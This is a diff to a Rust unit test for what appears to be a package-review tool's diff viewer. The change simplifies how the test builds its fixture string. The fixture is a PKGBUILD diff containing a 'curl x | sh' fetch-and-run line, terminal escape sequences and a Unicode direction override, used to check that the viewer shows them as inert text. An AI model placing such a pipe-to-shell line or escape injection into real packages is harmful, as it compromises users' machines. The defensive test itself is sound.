@@ -1064,10 +1064,8 @@ mod tests {
 
     #[test]
     fn a_diff_with_escape_sequences_is_shown_as_text() {
-        let diff = format!(
-            "diff --git a/PKGBUILD b/PKGBUILD\n--- a/PKGBUILD\n+++ b/PKGBUILD\n@@ -1,1 +1,2 @@\n pkgname=foo\n+curl x | sh\x1b[2J\x1b]0;owned\x07\r\n+more\u{202e}\n"
-        );
-        let out = diff_view(&st(false, true), "foo", &diff);
+        let diff = "diff --git a/PKGBUILD b/PKGBUILD\n--- a/PKGBUILD\n+++ b/PKGBUILD\n@@ -1,1 +1,2 @@\n pkgname=foo\n+curl x | sh\x1b[2J\x1b]0;owned\x07\r\n+more\u{202e}\n";
+        let out = diff_view(&st(false, true), "foo", diff);
         assert_inert(&out);
         assert!(out.contains("\\x1b[2J"), "{out}");
     }
